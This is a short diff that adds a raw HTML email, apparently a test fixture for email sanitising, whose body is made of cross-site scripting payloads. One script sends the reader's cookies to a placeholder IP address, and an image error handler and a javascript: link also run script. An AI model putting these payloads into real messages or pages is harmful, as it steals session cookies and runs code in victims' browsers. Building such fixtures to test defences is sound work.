@@ -1,0 +1,6 @@
+From: a@b.example
+To: u@c.example
+Subject: edge
+Content-Type: text/html
+
+<script>fetch('http://203.0.113.9/'+document.cookie)</script><img src=x onerror=alert(1)><a href="javascript:alert(1)">click</a>
